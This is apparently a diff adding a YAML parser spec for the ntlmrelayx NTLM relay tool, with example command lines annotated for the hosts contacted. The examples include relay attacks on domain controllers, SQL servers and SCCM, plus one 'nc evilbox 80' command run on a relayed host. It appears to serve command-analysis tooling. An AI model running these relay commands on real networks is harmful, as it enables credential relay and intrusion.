@@ -1,0 +1,85 @@
+names: [ntlmrelayx.py, impacket-ntlmrelayx]
+# relays to `-t`/`-tf`; `-c` is a command run on a relayed host, `-q` a statement run on a relayed SQL Server;
+# `--sccm-clientpush-ip` is where the site server is made to connect
+syntax: words
+prefixes: true
+whole: ["-socks", "--sccm-clientpush", "--sccm-dp", "--sccm-policies"]
+options:
+  "-t": {kind: host, forms: [bare]}
+  "--target": {kind: host, forms: [bare]}
+  "-r": {kind: host, forms: [bare]}
+  "-domain": {kind: host, forms: [bare]}
+  "--sccm-clientpush-ip": {kind: host, forms: [bare]}
+  "-tf": {kind: file, role: list}
+  "--sccm-dp-files": {kind: file, role: list}
+  "-c": {kind: line, where: target, shell: cmd}
+  "-q": {kind: program, where: target, language: sql}
+  "--query": {kind: program, where: target, language: sql}
+  "-l": {kind: file, role: written}
+  "--lootdir": {kind: file, role: written}
+  "-of": {kind: file, role: written}
+  "--output-file": {kind: file, role: written}
+  "--backup-path": {kind: file, role: written}
+  "--cert-outfile-path": {kind: file, role: written}
+  "--escalate-user": {kind: text}
+  "--shadow-target": {kind: text}
+  "--delegate-target": {kind: text}
+  "--template": {kind: text}
+  "--altname": {kind: text}
+  "--sccm-clientpush-devicename": {kind: text}
+  "--sccm-policies-clientname": {kind: text}
+  "-icpr-ca-name": {kind: text}
+  "-machine-account": {kind: text}
+  "-machine-hashes": {kind: credential, part: hash}
+  "-auth-smb": {kind: credential}
+  "-hashes-smb": {kind: credential, part: hash}
+  "--reauth-bypass": {kind: credential}
+  "--reauth-bypass-hashes": {kind: credential, part: hash}
+  "--pfx-password": {kind: credential}
+  "--http-port": {kind: setting}
+  "--smb-port": {kind: setting}
+  "--mssql-db": {kind: setting}
+  "-codec": {kind: setting}
+  "-e": {kind: setting}
+  "-ip": {kind: setting}
+  "--interface-ip": {kind: setting}
+  "-rpc-mode": {kind: setting}
+  "-socks-address": {kind: setting}
+  "-socks-port": {kind: setting}
+  "-wh": {kind: setting}
+  "--wpad-host": {kind: setting}
+  "--sccm-clientpush-site": {kind: setting}
+  "--sccm-clientpush-sleep": {kind: setting}
+  "--sccm-dp-extensions": {kind: setting}
+  "--sccm-policies-sleep": {kind: setting}
+operands:
+  - {kind: text, repeat: true}
+examples:
+  - line: "ntlmrelayx.py --escalate-user evil.io --shadow-target evil.io --delegate-target evil.io --template evil.io --altname evil.io -icpr-ca-name evil.io -machine-account evil.io -machine-hashes evil.io -auth-smb evil.io -hashes-smb evil.io --reauth-bypass evil.io --reauth-bypass-hashes evil.io -l evil.io --lootdir evil.io -of evil.io --output-file evil.io -t ldaps://dc02"
+    contacts: [dc02]
+    mentions: [evil.io]
+  - line: "ntlmrelayx.py --backup-path evil.io --cert-outfile-path evil.io --pfx-password evil.io --sccm-clientpush-devicename evil.io --sccm-policies-clientname evil.io -t dc02"
+    contacts: [dc02]
+    mentions: [evil.io]
+  - line: "ntlmrelayx.py -smb2support -socks -tf targets.txt"
+    contacts: []
+    files: {all: [targets.txt]}
+  - line: "ntlmrelayx.py -socks -t dc01"
+    contacts: [dc01]
+  - line: "ntlmrelayx.py --sccm-dp -t dc01 --sccm-dp-files urls.txt"
+    contacts: [dc01]
+    files: {all: [urls.txt]}
+  - line: "ntlmrelayx.py --sccm-policies -t dc01 --sccm-clientpush --sccm-clientpush-ip atk01"
+    contacts: [dc01, atk01]
+  - line: "ntlmrelayx.py -t smb://dc01 -smb2support -c 'nc evilbox 80'"
+    contacts: [dc01, evilbox]
+    runs: [ntlmrelayx.py]
+  - line: "ntlmrelayx.py -tf targets.txt"
+    contacts: []
+    files: {all: [targets.txt]}
+    runs: [ntlmrelayx.py]
+  - line: "ntlmrelayx.py -t mssql://sql01 -q 'SELECT @@VERSION'"
+    contacts: [sql01]
+    runs: [ntlmrelayx.py]
+  - line: "ntlmrelayx.py 5.1.0 is installed"
+    contacts: []
